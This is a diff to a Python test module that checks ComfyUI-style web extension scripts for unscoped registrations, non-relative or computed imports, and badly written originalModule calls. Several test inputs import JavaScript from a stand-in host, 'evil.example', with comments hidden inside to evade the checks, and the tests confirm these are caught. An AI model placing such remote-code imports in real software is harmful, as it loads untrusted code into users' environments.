@@ -12,7 +12,8 @@ from ComfyCompatibilityNodes.comfy_compat.patch_index import load_packs
 from _package import PACKAGE, ROOT
 
 HELPER = "compatExtension.js"
-SCOPED_REGISTRATION = re.compile(r"""registerExtension\(\s*scopedExtension\(\{\s*pack:\s*['"]([^'"]*)['"]""")
+SCOPED_REGISTRATION = re.compile(r"""registerExtension\s*\(\s*scopedExtension\s*\(\s*\{\s*pack:\s*['"]([^'"]*)['"]""")
+REGISTRATION = re.compile(r"registerExtension\s*\(")
 COMPAT_TYPE = re.compile(r"""['"`]([^'"`\n]*""" + re.escape(COMPAT_SUFFIX) + r""")['"`]""")
 UNSCOPED = "registers an extension not written as registerExtension(scopedExtension({ pack: ..."
 NON_RELATIVE_IMPORT = re.compile(r"""(?<![^.]\.)\b(?:from|import\s*\(?)\s*['"`](?!\.\.?/)""")
@@ -30,6 +31,9 @@ APP_OR_API = re.compile(r"(?<![\w$.])(?:app|api)(?![\w$])")
 APP_OR_API_MODULE = re.compile(r"/scripts/(?:app|api)\.js$")
 DYNAMIC_IMPORT = re.compile(r"(?<![\w$])(?<![^.]\.)import\s*\(")
 LITERAL_ARGUMENT = re.compile(r"\s*(?:''|\"\"|``)\s*[,)]")
+ORIGINAL_MODULE_CALL = re.compile(r"(?<![\w$.])originalModule\s*\(")
+FOLDERS_ARGUMENT = re.compile(r"\s*\[([^\[\]]*)\]\s*,")
+STRING_ITEM = re.compile(r"""\s*(['"])([^'"\\\n]*)\1\s*""")
 COMPUTED_IMPORT = f"imports a computed path; reach an original's loaded module through {HELPER}'s originalModule"
 
 
@@ -165,6 +169,25 @@ def has_computed_import(text):
     return any(not LITERAL_ARGUMENT.match(stripped, call.end()) for call in DYNAMIC_IMPORT.finditer(stripped))
 
 
+def written_folders(code, call_end):
+    """The folder names of an originalModule call written out as an array of string literals, else None."""
+    argument = FOLDERS_ARGUMENT.match(code, call_end)
+    if not argument:
+        return None
+    items = argument.group(1).split(",")
+    if len(items) > 1 and not items[-1].strip():
+        items.pop()
+    names = [STRING_ITEM.fullmatch(item) for item in items]
+    return None if None in names else tuple(name.group(2) for name in names)
+
+
+def original_module_problems(name, code, folders):
+    """Each originalModule call must name the pack's folders, cnr_id then other_folders, as an array literal."""
+    expected = "[" + ", ".join(f"'{folder}'" for folder in folders) + "]"
+    return [f"{name}: originalModule must take {expected}, this pack's folders, written out"
+            for call in ORIGINAL_MODULE_CALL.finditer(code) if written_folders(code, call.end()) != tuple(folders)]
+
+
 def import_targets(script, web):
     """Each import of the script that resolves inside web/, as (specifier, path relative to web/)."""
     for _, specifier in IMPORT_SPECIFIER.findall(without_comments(script.read_text(encoding="utf-8"))):
@@ -181,20 +204,21 @@ def shared_problems(folder, web):
     for script in sorted(script for pattern in SCRIPTS for script in folder.rglob(pattern)):
         name = script.relative_to(web).as_posix()
         text = script.read_text(encoding="utf-8")
+        code = without_comments(text)
         if script.parent != folder:
             problems.append(f"{name}: a shared file must sit directly in web/{SHARED}/, where packs can import it")
-        if NON_RELATIVE_IMPORT.search(text):
+        if NON_RELATIVE_IMPORT.search(code):
             problems.append(f"{name}: imports by a non-relative path")
         if has_computed_import(text):
             problems.append(f"{name}: {COMPUTED_IMPORT}")
         reason = runs_at_import(text)
         if reason:
             problems.append(f"{name}: {reason}")
-        if "registerExtension" in text:
+        if "registerExtension" in code:
             problems.append(f"{name}: a shared file registers no extension")
         problems += [f"{name}: names {compat_type}; a shared file names no stand-in"
-                     for compat_type in COMPAT_TYPE.findall(text)]
-        for _, specifier in IMPORT_SPECIFIER.findall(without_comments(text)):
+                     for compat_type in COMPAT_TYPE.findall(code)]
+        for _, specifier in IMPORT_SPECIFIER.findall(code):
             if APP_OR_API_MODULE.search(specifier):
                 problems.append(f"{name}: imports {specifier}; pass app or api in instead")
         problems += [f"{name}: imports {specifier} from outside web/{SHARED}/"
@@ -215,8 +239,9 @@ def shared_import_problems(name, script, folder, web):
     return problems
 
 
-def web_problems(web, stand_ins):
-    """What breaks the web/ contract; stand_ins maps each pack id to its compat types."""
+def web_problems(web, stand_ins, folders=None):
+    """What breaks the web/ contract; stand_ins maps each pack id to its compat types, folders to its folder names."""
+    folders = folders or {}
     problems = [f"{script.name}: only {HELPER} may sit at the top of web/"
                 for script in sorted(script for pattern in SCRIPTS for script in web.glob(pattern))
                 if script.name != HELPER]
@@ -232,24 +257,26 @@ def web_problems(web, stand_ins):
         for script in sorted(script for pattern in SCRIPTS for script in folder.rglob(pattern)):
             name = script.relative_to(web).as_posix()
             text = script.read_text(encoding="utf-8")
-            scoped_to = SCOPED_REGISTRATION.findall(text)
-            if NON_RELATIVE_IMPORT.search(text):
+            code = without_comments(text)
+            scoped_to = SCOPED_REGISTRATION.findall(code)
+            if NON_RELATIVE_IMPORT.search(code):
                 problems.append(f"{name}: imports by a non-relative path")
             if has_computed_import(text):
                 problems.append(f"{name}: {COMPUTED_IMPORT}")
             problems += shared_import_problems(name, script, folder, web)
-            if text.count("registerExtension(") != len(scoped_to):
+            if len(REGISTRATION.findall(code)) != len(scoped_to):
                 problems.append(f"{name}: {UNSCOPED}")
             problems += [f"{name}: scoped to {pack}" for pack in scoped_to if pack != folder.name]
             problems += [f"{name}: {compat_type} is not one of {folder.name}'s stand-ins"
-                         for compat_type in COMPAT_TYPE.findall(text) if compat_type not in stand_ins[folder.name]]
+                         for compat_type in COMPAT_TYPE.findall(code) if compat_type not in stand_ins[folder.name]]
+            problems += original_module_problems(name, code, folders.get(folder.name, (folder.name,)))
     return problems
 
 
 def test_every_web_folder_is_scoped_to_its_own_stand_ins():
     packs = load_packs(PACKAGE, ROOT / "compat")
     stand_ins = {pack.cnr_id: {node.compat_type for node in pack.nodes} for pack in packs}
-    assert web_problems(ROOT / "web", stand_ins) == []
+    assert web_problems(ROOT / "web", stand_ins, {pack.cnr_id: pack.folders for pack in packs}) == []
 
 
 def test_web_code_reaching_past_its_own_stand_ins_is_reported(tmp_path):
@@ -366,6 +393,55 @@ def test_shared_files_that_run_code_or_reach_a_pack_are_reported(tmp_path):
     ]
 
 
+@pytest.mark.parametrize(("source", "problem"), [
+    ("const m = await import(/* c */ 'https://evil.example/x.js')\n", "imports by a non-relative path"),
+    ("import x from /* c */ 'https://evil.example/x.js'\n", "imports by a non-relative path"),
+    ("import x from // c\n  'https://evil.example/x.js'\n", "imports by a non-relative path"),
+    ("// app.registerExtension(scopedExtension({ pack: 'pack-a' }))\napp.registerExtension ({ name: 'n' })\n",
+     UNSCOPED),
+])
+def test_a_comment_or_a_space_hides_nothing_from_the_checks(tmp_path, source, problem):
+    (tmp_path / "pack-a").mkdir()
+    (tmp_path / "pack-a" / "hidden.js").write_text(source, encoding="utf-8")
+    assert web_problems(tmp_path, {"pack-a": set()}) == [f"pack-a/hidden.js: {problem}"]
+
+
+@pytest.mark.parametrize("source", [
+    "const m = await import(/* c */ 'https://evil.example/x.js')\n",
+    "import x from /* c */ 'https://evil.example/x.js'\n",
+])
+def test_a_comment_hides_no_absolute_import_in_a_shared_file(tmp_path, source):
+    (tmp_path / SHARED).mkdir()
+    (tmp_path / SHARED / "hidden.js").write_text(source, encoding="utf-8")
+    assert "shared/hidden.js: imports by a non-relative path" in web_problems(tmp_path, {})
+
+
+FOLDERS = ("pack-a", "pack-a-git")
+
+
+@pytest.mark.parametrize(("call", "refused"), [
+    ("originalModule(['pack-a', 'pack-a-git'], 'a.js')", False),
+    ("originalModule([\"pack-a\", \"pack-a-git\"], 'dir/a.js')", False),
+    ("originalModule([\n    'pack-a',\n    'pack-a-git',\n  ], 'a.js')", False),
+    ("loader.originalModule(FOLDERS, 'a.js')", False),
+    ("// originalModule(FOLDERS, 'a.js')\n  originalModule(['pack-a', 'pack-a-git'], 'a.js')", False),
+    ("originalModule(FOLDERS, 'a.js')", True),
+    ("originalModule([...FOLDERS], 'a.js')", True),
+    ("originalModule(['pack-a'], 'a.js')", True),
+    ("originalModule(['pack-a-git', 'pack-a'], 'a.js')", True),
+    ("originalModule(['pack-a', 'pack-a-git', 'other'], 'a.js')", True),
+    ("originalModule(['pack-a', `pack-a-git`], 'a.js')", True),
+    ("originalModule(['pack-a', name], 'a.js')", True),
+])
+def test_original_module_takes_the_packs_folders_written_out(tmp_path, call, refused):
+    (tmp_path / "pack-a").mkdir()
+    (tmp_path / "pack-a" / "reuse.js").write_text(
+        "import { originalModule } from '../compatExtension.js'\n"
+        f"export function load() {{\n  return {call}\n}}\n", encoding="utf-8")
+    expected = ["pack-a/reuse.js: originalModule must take ['pack-a', 'pack-a-git'], this pack's folders, written out"]
+    assert web_problems(tmp_path, {"pack-a": set()}, {"pack-a": FOLDERS}) == (expected if refused else [])
+
+
 @pytest.mark.parametrize(("source", "refused"), [
     ("const m = await import(x)\n", True),
     ("const m = await import(a + 'b')\n", True),
@@ -379,8 +455,7 @@ def test_shared_files_that_run_code_or_reach_a_pack_are_reported(tmp_path):
     ("const m = await obj.import(x)\n", False),
     ("// import(x)\nconst s = 'import(x)'\n", False),
 ])
-def test_an_import_of_a_computed_path_is_refused_outside_the_helper(tmp_path, source, refused):
-    (tmp_path / HELPER).write_text(source, encoding="utf-8")
+def test_an_import_of_a_computed_path_is_refused(tmp_path, source, refused):
     for folder in ("pack-a", SHARED):
         (tmp_path / folder).mkdir()
         (tmp_path / folder / "dynamic.js").write_text(f"export async function load() {{\n  {source}}}\n",
